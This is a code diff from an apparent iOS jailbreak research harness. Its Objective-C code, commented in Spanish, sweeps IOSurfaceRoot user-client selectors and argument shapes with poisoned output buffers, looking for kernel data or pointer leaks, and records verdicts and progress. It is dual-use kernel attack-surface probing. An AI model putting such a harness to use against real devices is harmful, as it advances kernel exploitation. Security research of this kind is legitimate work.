+            // reloj o el tope pueden cortar justo ahi). En ese caso la Etapa B no hace ni una
+            // llamada y el corpus leia rama LIVE con stageB_calls = 0 y ni una linea que lo
+            // explicara: una rama viva que no corrio, indistinguible de una que corrio y callo.
+            if (m93_b_nshapes == 0) {
+                m93_branch = @"LIVE_NO_COMPLETE_SHAPES";
+                log(@"JB93-V2B: compuerta ABIERTA pero ninguna forma llego completa al ranking:");
+                log(@"JB93-V2B: la Etapa B no barre nada. NO EVALUADA, que no es lo mismo que muda.");
+            }
+        } else {
+            // RAMA NULA. Dos formas fijas, y cada una tiene un trabajo distinto:
+            //   sh 0  = (0 esc, 0 B, 0 esc, 0 B)      reproduce EXACTAMENTE la forma de
+            //           JB90 Vector E dentro del arnes de JB93. Si da lo mismo que dio E,
+            //           queda replicado; si no, el arnes y E discrepan y eso se sabe.
+            //   sh 15 = (0 esc, 0 B, 4 esc, 4096 B)   capacidad maxima: es la forma con la
+            //           que el kernel tendria mas sitio donde dejar algo si quisiera.
+            // Los indices salen de la misma aritmetica de bits que la Etapa A:
+            //   sh  0 -> ia=0 ib=0 ic=0 id=0 -> A=0 B=0 C=0 D=0
+            //   sh 15 -> ia=0 ib=0 ic=3 id=3 -> A=0 B=0 C=4 D=4096
+            m93_branch = @"NULL";
+            m93_b_shapes[0] = 0;
+            m93_b_shapes[1] = 15;
+            m93_b_nshapes = 2;
+        }
+
+        if (m93_b_nshapes > 0) {
+            log([NSString stringWithFormat:
+                 @"JB93-V2B: rama %@: %d formas x 246 selectores. Compuerta abierta=%d (aceptan %d formas, separan %d).",
+                 m93_branch, m93_b_nshapes, m93_gate_open, m93_accepted_shapes, m93_separating_shapes]);
+        }
+
+        for (int m93_bi = 0; m93_bi < m93_b_nshapes; m93_bi++) {
+            if (q93_halt) { break; }
+            if (isr_stopped()) { m93_aborted = 1; break; }
+            if (q93_elapsed_ms() >= Q93_BUDGET_MS) { m93_aborted = 1; break; }
+
+            const int m93_sh = m93_b_shapes[m93_bi];
+            if (m93_sh < 0 || m93_sh >= m93_shapes_total) { continue; }
+            const uint32_t m93_in_s  = m93_A[(m93_sh >> 6) & 3];
+            const size_t   m93_in_b  = m93_B[(m93_sh >> 4) & 3];
+            const uint32_t m93_out_s = m93_C[(m93_sh >> 2) & 3];
+            const size_t   m93_out_b = m93_D[m93_sh & 3];
+            // La linea base de esta forma ya se pago en la Etapa A: el control fuera de
+            // rango de la misma forma. Reutilizarla cuesta cero llamadas. Si en la rama
+            // NULA esa forma no llego a correr su control (reloj), no hay linea base y el
+            // conteo de desviaciones queda sin evaluar para esa forma en vez de inventarse.
+            const int m93_have_base = m93_shape[m93_sh].m93_f_oor_ran;
+            const unsigned int m93_base = m93_shape[m93_sh].m93_f_oor_kr;
+
+            isr_append_log(@"JB93-cursor.log", [NSString stringWithFormat:
+                @"PRE V2B-sh%03d-i%u-b%zu-o%u-c%zu base=%@0x%08X",
+                m93_sh, (unsigned)m93_in_s, m93_in_b, (unsigned)m93_out_s, m93_out_b,
+                (m93_have_base == 1) ? @"" : @"SIN-BASE:", m93_base]);
+
+            int m93_swept = 0;
+            for (int m93_s = 0; m93_s < m93_sel_span; m93_s++) {
+                if (q93_halt) { break; }
+                if (isr_stopped()) { m93_aborted = 1; break; }
+                if (q93_elapsed_ms() >= Q93_BUDGET_MS) { m93_aborted = 1; break; }
+                if (m93_excluded((uint32_t)m93_s) != 0) { continue; }
+
+                @autoreleasepool {
+                    NSMutableDictionary *m93_rec = q93_run_cell(@"V2B", q93_conn_iosurf, (uint32_t)m93_s,
+                                                                m93_in_s, m93_in_b,
+                                                                m93_out_s, m93_out_b, Q93_POISON_A);
+                    m93_tally(m93_rec);
+                    if (m93_called(m93_rec)) {
+                        m93_stageB_calls++;
+                        m93_swept++;
+                        unsigned int m93_kr = m93_code(m93_rec);
+                        if (m93_kr == m93_badarg) {
+                            m93_badarg_cells++;
+                        } else {
+                            m93_stageB_accepted++;
+                            m93_accepted_cells++;
+                            m93_emit([NSString stringWithFormat:
+                                @"JB93-V2B: ACEPTADA forma %d sel %d -> 0x%08X (clave %@)",
+                                m93_sh, m93_s, m93_kr, m93_ckey(m93_rec)]);
+                        }
+                        if (m93_have_base == 1 && m93_kr != m93_base) {
+                            m93_stageB_offbaseline++;
+                            if (m93_s >= 64) { m93_stageB_high_offbaseline++; }
+                        }
+                    }
+                    // Latido cada 64 selectores BARRIDOS. El cursor por llamada costaria
+                    // 492 a 984 fsync aqui solo. Con 246 selectores barridos por forma salen
+                    // TRES latidos por forma (en el 64, el 128 y el 192), no cuatro, y acotan
+                    // la perdida a 64 selectores.
+                    if (m93_swept > 0 && (m93_swept % 64) == 0) {
+                        isr_append_log(@"JB93-cursor.log", [NSString stringWithFormat:
+                            @"BEAT V2B-sh%03d sel=%d barridos=%d acc=%d off=%d",
+                            m93_sh, m93_s, m93_swept, m93_stageB_accepted, m93_stageB_offbaseline]);
+                    }
+                }
+            }
+
+            isr_append_log(@"JB93-cursor.log", [NSString stringWithFormat:
+                @"ROW-END V2B-sh%03d barridos=%d acc=%d off=%d alto_off=%d",
+                m93_sh, m93_swept, m93_stageB_accepted, m93_stageB_offbaseline,
+                m93_stageB_high_offbaseline]);
+            isr_checkpoint(@"JB93-progress.json", @{
+                @"stage":      @"V2B",
+                @"shape":      @(m93_sh),
+                @"calls":      @((long)q93_calls_made),
+                @"accepted":   @(m93_accepted_cells),
+                @"elapsed_ms": @((int)q93_elapsed_ms())
+            });
+        }
+
+        if (q93_halt || isr_stopped()) { m93_aborted = 1; }
+        // INTEGRACION: una parada detectada por los break de esta region no vuelve a entrar en
+        // q93_run_cell, que es el unico sitio donde se levanta q93_aborted_by_stop. Sin esta
+        // linea, una corrida que el usuario detuvo durante V2 publicaba vec93_aborted_by_stop=0
+        // y el corpus la leia como una corrida completa que simplemente no vio nada.
+        if (isr_stopped()) { q93_aborted_by_stop = 1; q93_halt = YES; }
+
+        // ================================================================================
+        // 3.5  VEREDICTO Y CLAVES
+        // ================================================================================
+        // La escalera de la especificacion tiene cuatro estados pero NO es total: si la
+        // Etapa A termina sin aborto y aun asi no llega a 1536 llamadas -- cosa que ocurre
+        // cuando la guarda de invocacion o el tope de llamadas saltan celdas sin levantar
+        // q93_halt -- ninguna de sus cuatro condiciones se cumple y la corrida publicaria
+        // el valor inicial de la variable. Aqui se cierra con un else explicito y se amplia
+        // la condicion de PARTIAL a "aborto O rejilla incompleta", que es exactamente lo
+        // que esa rama quiere decir.
+        //
+        // SEGUNDO CAMBIO DE ORDEN, Y LA RAZON: ORACLE_REVIVED va ANTES que PARTIAL. La
+        // regla de la casa es que una parada convierte un CERO en NO EVALUADO; no dice, ni
+        // puede decir, que una parada borre un POSITIVO ya medido. Una forma que separo del
+        // control fuera de rango separo, y que el usuario pulsara Detener en la forma 50 no
+        // deshace la medida de la forma 3. Con el orden del enunciado, la unica cosa que
+        // este vector existe para encontrar quedaria enterrada bajo la etiqueta de "no
+        // evaluado". Lo parcial de la corrida sigue dicho, y bien visible, en
+        // vecQ2_aborted, vecQ2_shapes_run y vecQ2_stageA_calls.
+        if (m93_aborted != 0 && m93_stageA_calls == 0) {
+            m93_verdict = @"V2_NOT_EVALUATED";
+        } else if (m93_separating_shapes >= 1 || m93_accepted_shapes >= 1) {
+            // INTEGRACION: la escalera leia SOLO m93_separating_shapes. La separacion exige
+            // que el control fuera de rango de esa misma forma haya corrido Y que su codigo
+            // difiera del de la sonda. Si el control fuera de rango y las cinco sondas
+            // devolvieran todos el MISMO codigo distinto de BadArgument -- por ejemplo
+            // 0xE00002C1, kIOReturnNotPrivileged, que es perfectamente posible en un sandbox
+            // de tercero -- ninguna forma separa, pero las 1280 celdas en rango SON aceptadas,
+            // el oraculo de aridad SI funciono y la compuerta del pie se abre. Con la escalera
+            // anterior eso se publicaba como V2_PREDISPATCH_BADARG junto a accepted_cells=1280:
+            // el veredicto contradiciendo a su propio contador.
+            m93_verdict = @"V2_ORACLE_REVIVED";
+        } else if (m93_aborted != 0 || m93_stageA_calls != m93_stageA_expected) {
+            m93_verdict = @"V2_PARTIAL_NOT_EVALUATED";
+        } else {
+            m93_verdict = @"V2_PREDISPATCH_BADARG";
+        }
+
+        results[@"vecQ2_shapes_total"]         = @(m93_shapes_total);
+        results[@"vecQ2_shapes_run"]           = @(m93_shapes_run);
+        results[@"vecQ2_stageA_calls"]         = @(m93_stageA_calls);
+        results[@"vecQ2_accepted_cells"]       = @(m93_accepted_cells);
+        results[@"vecQ2_accepted_shapes"]      = @(m93_accepted_shapes);
+        results[@"vecQ2_separating_shapes"]    = @(m93_separating_shapes);
+        results[@"vecQ2_kr_histogram"]         = [m93_kr_hist copy];
+        results[@"vecQ2_winners"]              = [m93_winners copy];
+        results[@"vecQ2_branch"]               = m93_branch;
+        results[@"vecQ2_stageB_calls"]         = @(m93_stageB_calls);
+        results[@"vecQ2_stageB_accepted"]      = @(m93_stageB_accepted);
+        results[@"vecQ2_stageD_calls"]         = @(m93_stageD_calls);
+        results[@"vecQ2_stageD_success"]       = @(m93_stageD_success);
+        results[@"vecQ2_stageD_diff_bytes"]    = @((int)m93_stageD_diff_bytes);
+        results[@"vecQ2_stageD_state"]         = m93_stageD_state;
+        results[@"vecQ2_excluded_hard"]        = @[ @(m93_hard_excl[0]), @(m93_hard_excl[1]),
+                                                    @(m93_hard_excl[2]), @(m93_hard_excl[3]) ];
+        results[@"vecQ2_excluded_quarantine"]  = @[ @(m93_quar_excl[0]), @(m93_quar_excl[1]),
+                                                    @(m93_quar_excl[2]), @(m93_quar_excl[3]),
+                                                    @(m93_quar_excl[4]), @(m93_quar_excl[5]) ];
+        results[@"vecQ2_invoke_capped"]        = [m93_invoke_capped copy];
+        results[@"vecQ2_aborted"]              = @(m93_aborted);
+        results[@"vecQ2_verdict"]              = m93_verdict;
+
+        // Claves adicionales, todas con el prefijo de este autor. Ninguna sustituye a una
+        // de la especificacion: cada una sostiene un numero que la lista de arriba deja sin
+        // contexto suficiente para leerse solo.
+        results[@"vecQ2_gate_open"]                 = @(m93_gate_open);
+        results[@"vecQ2_stageA_shapes_complete"]    = @(m93_shapes_complete);
+        results[@"vecQ2_stageA_skipped_cells"]      = @(m93_stageA_skipped);
+        results[@"vecQ2_stageA_expected_calls"]     = @(m93_stageA_expected);
+        results[@"vecQ2_badarg_cells"]              = @(m93_badarg_cells);
+        results[@"vecQ2_stageB_offbaseline"]        = @(m93_stageB_offbaseline);
+        results[@"vecQ2_stageB_high_sel_offbaseline"] = @(m93_stageB_high_offbaseline);
+        results[@"vecQ2_stageA_ctl_diff_bytes"]     = @((int)m93_stageA_ctl_diff);
+        results[@"vecQ2_stageD_ctl_diff_bytes"]     = @((int)m93_stageD_ctl_diff);
+        results[@"vecQ2_stageD_accepted"]           = @(m93_stageD_accepted);
+        results[@"vecQ2_stageD_ctl_ran"]            = @(m93_stageD_ctl_ran);
+        results[@"vecQ2_stageA_ctl_called"]         = @(m93_stageA_ctl_called);
+        results[@"vecQ2_stage_order"]               = @"A,D,B";
+        results[@"vecQ2_scope"] =
+            @"V2 barre la TRIPLETA de aridad sobre IOSurfaceRoot tipo 0 y mide una sola cosa: "
+             "si alguna forma logra que un selector EN RANGO conteste algo distinto de "
+             "0xE00002C2. Un codigo distinto de BadArgument demuestra que los cinco caminos "
+             "previos al despacho de IOUserClient2022::dispatchExternalMethod (selector fuera "
+             "de rango mas los cuatro chequeos de aridad) quedaron atras, y por tanto que el "
+             "cuerpo del metodo PUDO tocar el bufer de salida; no demuestra que lo tocara. "
+             "Si ninguna forma lo logra, el cero de JB90-E queda EXPLICADO como rechazo previo "
+             "al despacho, que es un resultado publicable, y NO queda convertido en cero fugas. "
+             "Las listas de exclusion son POR OBJETIVO: los selectores 9, 11, 17 y 18 no se "
+             "llaman nunca en IOSurfaceRoot, y el 11 del scaler si se llama porque pertenece a "
+             "otra tabla de despacho y es el unico KERN_SUCCESS conocido del proyecto. Los seis "
+             "selectores en cuarentena no se llaman en NINGUNA etapa de V2. "
+             "ALCANCE DE vecQ2_accepted_cells: cuenta SOLO celdas de IOSurfaceRoot (etapas A "
+             "y B), porque es la cifra que responde a la pregunta de V2. Las celdas aceptadas "
+             "del scaler van aparte, en vecQ2_stageD_accepted. f93_accepted_cells, que es la "
+             "que gobierna la compuerta del pie, la deriva el Autor 4 recorriendo el libro "
+             "mayor y por tanto abarca los dos objetivos: las dos cifras NO tienen por que "
+             "coincidir y no deben compararse como si fueran la misma. Los bytes movidos por "
+             "los controles fuera de rango no entran en ninguna cifra de V2: viven solos en "
+             "vecQ2_stageA_ctl_diff_bytes y vecQ2_stageD_ctl_diff_bytes, y deben ser cero. "
+             "LIMITE DE LA EXCLUSION, DICHO SIN ADORNOS: las listas excluyen NUMEROS de selector, "
+             "no comportamientos. Esta misma clave reconoce mas arriba que no existe ninguna tabla "
+             "publica de selectores de IOSurfaceRootUserClient para iOS 17, 18, 26 ni 27, y que la "
+             "numeracion se movio entre versiones. Por tanto excluir el 9, el 11, el 17 y el 18 "
+             "NO garantiza que no se llame a ninguna escritura: garantiza que no se llama a los "
+             "numeros que en iOS 11 a 16 eran escrituras. Lo que de verdad acota el riesgo es "
+             "estructural y se puede comprobar: la Etapa A hace UNA sola llamada por (selector, "
+             "forma), el tope de invocacion de q93_run_cell corta cualquier selector tras 32 "
+             "exitos, y todo bufer de entrada va a ceros.";
+
+        log([NSString stringWithFormat:
+             @"JB93-V2: VEREDICTO %@ | rama %@ | A=%d B=%d D=%d llamadas | aceptadas=%d | separan=%d formas | abortado=%d",
+             m93_verdict, m93_branch, m93_stageA_calls, m93_stageB_calls, m93_stageD_calls,
+             m93_accepted_cells, m93_separating_shapes, m93_aborted]);
+        // INTEGRACION: estas tres lineas afirman un hecho concreto ("las 256 formas
+        // devolvieron BadArgument") y por tanto se condicionan al hecho, no solo al nombre del
+        // veredicto: hacen falta celdas BadArgument de verdad y CERO celdas aceptadas.
+        if ([m93_verdict isEqualToString:@"V2_PREDISPATCH_BADARG"] &&
+            m93_badarg_cells > 0 && m93_accepted_cells == 0) {
+            log(@"JB93-V2: Las 256 formas devolvieron BadArgument en los cinco selectores sonda.");
+            log(@"JB93-V2: Eso EXPLICA el 256/256 de JB90-E: en este user client BadArgument es");
+            log(@"JB93-V2: anterior al despacho. NO significa cero fugas: significa NO EVALUADO.");
+        } else if ([m93_verdict isEqualToString:@"V2_ORACLE_REVIVED"]) {
+            log([NSString stringWithFormat:
+                 @"JB93-V2: EL ORACULO REVIVE: %d formas separan del control fuera de rango. Los bufers de esas celdas SI se pueden leer.",
+                 m93_separating_shapes]);
+        }
+        isr_append_log(@"JB93-bytes.log", [NSString stringWithFormat:
+            @"V2 FIN: verdict=%@ branch=%@ gate=%d A=%d B=%d D=%d acc=%d sep=%d badarg=%d stageD=%@ aborted=%d elapsed=%dms",
+            m93_verdict, m93_branch, m93_gate_open, m93_stageA_calls, m93_stageB_calls,
+            m93_stageD_calls, m93_accepted_cells, m93_separating_shapes, m93_badarg_cells,
+            m93_stageD_state, m93_aborted, (int)q93_elapsed_ms()]);
+        isr_checkpoint(@"JB93-progress.json", @{
+            @"stage":      @"V2-END",
+            @"shape":      @(-1),
+            @"calls":      @((long)q93_calls_made),
+            @"accepted":   @(m93_accepted_cells),
+            @"elapsed_ms": @((int)q93_elapsed_ms())
+        });
+        // ===== FIN JB93 REGION 3 =====
+        // ===================================================================================
+        // ===== JB93 REGION 4: V3 DETERMINISMO Y DOBLE VENENO  (AUTOR 3) =====
+        // ===================================================================================
+        //
+        // QUE ANADE V3 QUE V1 Y V2 NO PUEDEN DAR.
+        // V2 llama cada celda UNA vez y con UN veneno. Con eso, "byte == 0xAA" es ambiguo de
+        // dos maneras distintas y ninguna de las dos se puede resolver desde una sola pasada:
+        //   (a) el kernel no toco el byte, o
+        //   (b) el kernel escribio un 0xAA literal encima del 0xAA que pintamos.
+        // Y "byte != 0xAA" no dice si ese valor es ESTABLE o si cambia en cada llamada. V3
+        // resuelve las dos cosas con el mismo gasto: tres repeticiones con 0xAA y tres con
+        // 0x55. El byte que vuelve 0xAA bajo veneno 0xAA y 0x55 bajo veneno 0x55 es, por
+        // construccion, un byte que el kernel NO escribio; cualquier otra combinacion dice
+        // algo, y el cuadro de 4.x de abajo dice exactamente que.
+        //
+        // POR QUE IMPORTA AUNQUE LA CORRIDA PROBABLE MIDA CERO. Sin la segunda pasada, un
+        // kernel que escriba 0xAA es indistinguible de un kernel que no escriba nada, y este
+        // proyecto habria contado ese caso como un cero medido. V3 existe para que ese cero,
+        // si aparece, sea un cero CON anticoincidencia detras y no un cero por ceguera del
+        // instrumento.
+        //
+        // CONTROL DE FLUJO: esta region no contiene ni un `done(results); return;` ni un
+        // `goto`. Un return saldria del bloque dispatch_async y mataria en silencio a V4 y al
+        // pie entero, dejando al usuario sin veredicto y sin fichero de firmas. Todo fallo se
+        // maneja poniendo n93_aborted = 1 y CAYENDO por los condicionales hasta el pie comun.
+        // isr_stopped() y q93_halt se consultan en cada iteracion de cada bucle; se sale con
+        // break.
+        //
+        // FRONTERA DE AUTOR. V3 llama a q93_run_cell y no reimplementa nada: no toca ningun
+        // bufer, ningun contador IN/OUT y ningun IOConnectCallMethod. Lee q93_ledger SOLO para
+        // rankear, y no lee NINGUNA variable del Autor 2 (ver la nota n93-D1 sobre la lista de
+        // cuarentena). Todo identificador declarado aqui lleva el prefijo n93_.
+
+        int  n93_aborted  = 0;
+        long n93_calls    = 0L;
+
+        // --- n93-D1: DESVIACION DELIBERADA DE LA SPEC, Y POR QUE ----------------------------
+        // La spec dice a la vez dos cosas incompatibles: (i) "Lee de m93_: unicamente
+        // m93_quar_excl", y (ii) "Frontera critica: ... el Autor 3 puede compilar y probar su
+        // region aunque la Region 3 este vacia". m93_quar_excl es un array const declarado
+        // DENTRO de la Region 3. Si la Region 3 esta vacia, leerlo no compila, y la propiedad
+        // que la spec llama "critica" se pierde. La propiedad es la que vale mas, asi que V3
+        // declara su PROPIA copia. Las dos listas tienen que ser identicas valor a valor; si
+        // alguien cambia una, tiene que cambiar la otra, y por eso van los dos comentarios
+        // pegados al numero y no un "ver Region 3". El coste de la copia es una linea; el
+        // coste de la dependencia era que esta region no compilase sola.
+        // INTEGRACION: estas dos listas eran una COPIA de las de la Region 3, que a su vez
+        // eran una copia de las de la Region 1. Tres copias de las mismas seis constantes son
+        // tres sitios donde pueden divergir sin que nada se queje. Ahora son ALIAS de los
+        // unicos arrays, los de ambito de fichero de la Region 1, de los que tambien sale la
+        // huella de rejilla. El bloque n93_excluded_sel captura punteros, no arrays, que es
+        // precisamente lo que el compilador permite, asi que esta region sigue compilando sola
+        // y ya no depende de que nadie se acuerde de editar tres sitios a la vez.
+        const uint32_t *const n93_quar_excl = q93_fp_q;
+        //   0, 6 = create surface (toman referencias)
+        //   1    = release_surface
+        //  14,15 = increment/decrement_use_count
+        //  33    = set_indexed_timestamp (primitiva de ESCRITURA en el codigo publico)
+        // Los cuatro de exclusion DURA (9, 11, 17, 18 en IOSurfaceRoot) no hacen falta aqui:
+        // nadie los llama en ninguna etapa, asi que no pueden estar en el libro mayor y no
+        // pueden salir elegidos. Se repiten igualmente en el filtro por si una etapa futura
+        // los metiera: un filtro que depende de que otro autor no se equivoque no es un filtro.
+        const uint32_t *const n93_hard_excl = q93_fp_x;
+
+        // Las seis celdas fijas de la rama NEGATIVE_REPLICATION. Los tres selectores estan
+        // documentados publicamente como LECTURAS (8 get_ycbcrmatrix, 13 get_limits,
+        // 28 s_get_bulk_attachments) y 28 es el unico de la familia del que se ha publicado un
+        // volcado con punteros de kernel. Las dos formas son (0,0,0,0) -- capacidad cero en los
+        // dos canales, que es la forma del unico KERN_SUCCESS de la historia del proyecto -- y
+        // (0,0,4,4096), la de capacidad maxima de la rejilla.
+        const uint32_t n93_repl_sel[3] = { 8u, 13u, 28u };
+        const uint32_t n93_repl_outS[2] = { 0u, 4u };
+        const size_t   n93_repl_outB[2] = { 0u, 4096u };
+
+        // --- Lectores defensivos del registro de celda -------------------------------------
+        // El esquema de 22 claves es inmutable y lo llena el Autor 1, pero un registro
+        // SKIPPED_* no pasa por los pasos 14..18 de q93_run_cell, asi que sus campos numericos
+        // pueden no existir. Pedir intValue a un nil devuelve 0 en ObjC, y un 0 silencioso en
+        // diffB o en kr_raw es justo el valor que haria pasar una celda que nunca se llamo por
+        // una celda medida. Se lee con tipo comprobado y con un valor por defecto EXPLICITO.
+        int (^n93_num)(NSDictionary *, NSString *, int) =
+            ^int(NSDictionary *n93_d, NSString *n93_k, int n93_dflt) {
+                if (![n93_d isKindOfClass:[NSDictionary class]]) { return n93_dflt; }
+                id n93_v = n93_d[n93_k];
+                if ([n93_v isKindOfClass:[NSNumber class]]) { return [(NSNumber *)n93_v intValue]; }
+                return n93_dflt;
+            };
+        // kr_raw es un long long en el esquema: 0xE00002C2 vale 3758097090, que NO CABE en
+        // int. Leerlo con intValue y compararlo contra (int)0xE00002C2 funciona de casualidad
+        // porque los dos lados truncan igual; basta con que alguien cambie uno de los dos
+        // lados para que la comparacion deje de significar lo que dice. Se lee a 64 bits.
+        long long (^n93_num64)(NSDictionary *, NSString *, long long) =
+            ^long long(NSDictionary *n93_d, NSString *n93_k, long long n93_dflt) {
+                if (![n93_d isKindOfClass:[NSDictionary class]]) { return n93_dflt; }
+                id n93_v = n93_d[n93_k];
+                if ([n93_v isKindOfClass:[NSNumber class]]) { return [(NSNumber *)n93_v longLongValue]; }
+                return n93_dflt;
+            };
+        NSString *(^n93_text)(NSDictionary *, NSString *) =
+            ^NSString *(NSDictionary *n93_d, NSString *n93_k) {
+                if (![n93_d isKindOfClass:[NSDictionary class]]) { return @""; }
+                id n93_v = n93_d[n93_k];
+                if ([n93_v isKindOfClass:[NSString class]]) { return (NSString *)n93_v; }
+                return @"";
+            };
+        // Una celda SKIPPED_HALT / SKIPPED_CAP / SKIPPED_INVOKE_GUARD NO HIZO LA LLAMADA.
+        // ESTE ES EL FILTRO MAS IMPORTANTE DE TODA LA REGION. Sin el, la rama
+        // ACCEPTED_FALLBACK -- que selecciona por "kr != 0xE00002C2" -- admitiria cualquier
+        // celda saltada cuyo kr_raw quedase en 0, y V3 repetiria seis veces una celda que
+        // nadie llamo nunca, publicando determinismo perfecto sobre un bufer que el kernel no
+        // vio. El contrato publica kr_name; el prefijo SKIPPED es la unica senal estructural
+        // de "no hubo llamada" que el esquema de 22 claves ofrece, asi que se deriva de ahi.
+        BOOL (^n93_skipped)(NSDictionary *) = ^BOOL(NSDictionary *n93_d) {
+            return [n93_text(n93_d, @"kr_name") hasPrefix:@"SKIPPED"];
+        };
+        BOOL (^n93_excluded_sel)(uint32_t) = ^BOOL(uint32_t n93_s) {
+            for (int n93_i = 0; n93_i < 6; n93_i++) { if (n93_quar_excl[n93_i] == n93_s) { return YES; } }
+            for (int n93_i = 0; n93_i < 4; n93_i++) { if (n93_hard_excl[n93_i] == n93_s) { return YES; } }
+            return NO;
+        };
+
+        // --- Conversion del campo hex del registro a bytes ----------------------------------
+        // n93-D2: DESVIACION. La spec define el cuadro de doble veneno "byte a byte sobre la
+        // region examinada", pero el esquema de 22 claves -- que la propia spec declara
+        // INMUTABLE -- no publica la imagen completa del bufer: publica diffB (cuenta sobre la
+        // region ENTERA), hash (FNV-1a sobre la region ENTERA) y hex (los primeros 256 bytes
+        // como mucho). Las dos unicas salidas posibles eran romper el esquema o leer el bufer
+        // del Autor 1 por detras; las dos son peores que la tercera. V3 hace el cuadro byte a
+        // byte sobre la VENTANA de hex y PUBLICA cuantos bytes comparo frente a cuantos
+        // examino, de modo que nadie pueda leer el cuadro como si cubriera 4096 bytes. Los
+        // hechos de region completa (cuantos bytes escribio el kernel, y si el contenido es
+        // estable) siguen saliendo de diffB y de hash, que si cubren todo.
+        int (^n93_nib)(unichar) = ^int(unichar n93_c) {
+            if (n93_c >= '0' && n93_c <= '9') { return (int)(n93_c - '0'); }
+            if (n93_c >= 'A' && n93_c <= 'F') { return (int)(n93_c - 'A') + 10; }
+            if (n93_c >= 'a' && n93_c <= 'f') { return (int)(n93_c - 'a') + 10; }
+            return -1;
+        };
+        NSData *(^n93_unhex)(NSString *) = ^NSData *(NSString *n93_hx) {
+            if (![n93_hx isKindOfClass:[NSString class]]) { return [NSData data]; }
+            NSUInteger n93_hn = [n93_hx length];
+            if (n93_hn < 2) { return [NSData data]; }
+            NSMutableData *n93_md = [NSMutableData dataWithLength:(n93_hn / 2)];
+            unsigned char *n93_p = (unsigned char *)[n93_md mutableBytes];
+            if (n93_p == NULL) { return [NSData data]; }
+            NSUInteger n93_got = 0;
+            for (NSUInteger n93_i = 0; (n93_i + 1) < n93_hn; n93_i += 2) {
+                int n93_hi = n93_nib([n93_hx characterAtIndex:n93_i]);
+                int n93_lo = n93_nib([n93_hx characterAtIndex:(n93_i + 1)]);
+                // Un caracter no hexadecimal solo puede venir de un registro corrupto. Se para
+                // en seco y se devuelve lo convertido hasta ahi: inventar bytes seria peor.
+                if (n93_hi < 0 || n93_lo < 0) { break; }
+                n93_p[n93_got] = (unsigned char)((n93_hi << 4) | n93_lo);
+                n93_got++;
+            }
+            [n93_md setLength:n93_got];
+            return n93_md;
+        };
+
+        // --- Emisor con tope ----------------------------------------------------------------
+        // log() salta al hilo PRINCIPAL para un append de @State de SwiftUI y isr_append_log
+        // hace open/write/fsync/close.
+        // EL TOPE DE 48 ES UNA COTA DEFENSIVA, NO UNA COTA ACTIVA, y se dice para que nadie
+        // lea rigor donde no lo hay: V3 emite por CELDA y no por llamada, con 12 celdas como
+        // maximo, asi que con el calendario publicado no se pasa de unas 20 lineas y el tope
+        // no llega a actuar en ninguna corrida posible de esta version. Existe porque una
+        // edicion futura que suba Q93_V3_MAX_CELLS o emita por repeticion si lo alcanzaria, y
+        // 72 saltos al hilo principal seguidos son el watchdog que este vector evita.
+        __block int n93_lines = 0;
+        void (^n93_emit)(NSString *) = ^(NSString *n93_s) {
+            if (n93_lines < 48) { log(n93_s); n93_lines++; }
+            isr_append_log(@"JB93-bytes.log", n93_s);
+        };
+
+        // -- SELECCION DE CELDAS ------------------------------------------------------------
+        // Tres fuentes, en orden de preferencia. LAS TRES SON ALCANZABLES y la tercera es la
+        // probable en este aparato:
+        //   DIFF_RANKED          se toma si alguna celda del libro mayor devolvio al menos un
+        //                        byte distinto del veneno. Corrida concreta: la Etapa D del
+        //                        scaler responde KERN_SUCCESS con D=4096 y copia algo.
+        //   ACCEPTED_FALLBACK    se toma si no hay bytes pero si hay celdas con un
+        //                        kern_return_t distinto de 0xE00002C2 en un selector en rango.
+        //                        Corrida concreta: alguna forma de la Etapa A acierta la
+        //                        aridad y contesta NotPrivileged (0xE00002C1) sin copiar nada.
+        //   NEGATIVE_REPLICATION se toma si no hay ni lo uno ni lo otro. ESTA ES LA CORRIDA
+        //                        MAS PROBABLE: JB90-E obtuvo 0xE00002C2 en 256 de 256. En esa
+        //                        rama V3 es un control negativo replicado y lo que establece
+        //                        es que el camino BadArgument es determinista y deja el bufer
+        //                        intacto seis veces seguidas con dos venenos distintos.
+        // Ninguna de las tres es codigo muerto, y V3 SIEMPRE corre algo.
+        NSString *n93_source = @"NOT_RUN";
+        NSMutableArray *n93_cells = [NSMutableArray array];
+        int n93_skipped_other_target = 0;   // celdas descartadas por no ser IOSurfaceRoot
+        int n93_skipped_quarantine   = 0;   // celdas descartadas por selector en cuarentena
+        int n93_skipped_nocall       = 0;   // celdas descartadas por ser SKIPPED_*
+        int n93_skipped_nosel        = 0;   // INTEGRACION: descartadas por no llevar sel usable
+
+        if (isr_stopped() || q93_halt) {
+            n93_aborted = 1;
+            n93_emit(@"JB93-V3: NO SE EJECUTA: la corrida ya estaba detenida o el presupuesto agotado al llegar aqui.");
+        } else {
+            // Candidatos: se recorre el libro mayor UNA vez y se anota el indice, que es el
+            // desempate determinista del orden. sortedArrayUsingComparator NO garantiza
+            // estabilidad, asi que sin el indice dos corridas identicas podrian elegir celdas
+            // distintas y el join de V4 compararia dos calendarios distintos sin saberlo.
+            NSMutableArray *n93_cand = [NSMutableArray array];
+            NSUInteger n93_ln = [q93_ledger count];
+            for (NSUInteger n93_i = 0; n93_i < n93_ln; n93_i++) {
+                @autoreleasepool {
+                    id n93_raw = q93_ledger[n93_i];
+                    if (![n93_raw isKindOfClass:[NSDictionary class]]) { continue; }
+                    NSDictionary *n93_r = (NSDictionary *)n93_raw;
+                    if (n93_skipped(n93_r)) { n93_skipped_nocall++; continue; }
+                    // n93-D3: DESVIACION. V3 se queda SOLO con celdas de IOSurfaceRoot. La
+                    // lista de importaciones del Autor 3 incluye q93_conn_iosurf y NO incluye
+                    // q93_conn_scaler, asi que una celda de la Etapa D elegida por ranking no
+                    // se podria volver a llamar contra su propia conexion. Repetirla contra la
+                    // de IOSurfaceRoot seria llamar a OTRO selector 11, de OTRA tabla de
+                    // despacho, bajo la misma clave canonica: una mentira en el libro mayor.
+                    // Ademas el scaler es el control POSITIVO de V2 y seis llamadas mas con
+                    // dos venenos gastarian su tope de invocacion sin anadir nada. Se cuentan
+                    // aparte y se publican para que el descarte sea visible, no silencioso.
+                    if (![n93_text(n93_r, @"target") isEqualToString:@"IOSurfaceRoot"]) {
+                        n93_skipped_other_target++; continue;
+                    }
+                    // Un registro sin sel no se puede volver a llamar: no hay forma que
+                    // repetir. Se descarta en vez de caer a un selector por defecto, que
+                    // seria llamar a algo que nadie pidio.
+                    long long n93_sel64 = n93_num64(n93_r, @"sel", -1LL);
+                    if (n93_sel64 < 0LL || n93_sel64 > 0xFFFFFFLL) { n93_skipped_nosel++; continue; }
+                    uint32_t n93_sel = (uint32_t)n93_sel64;
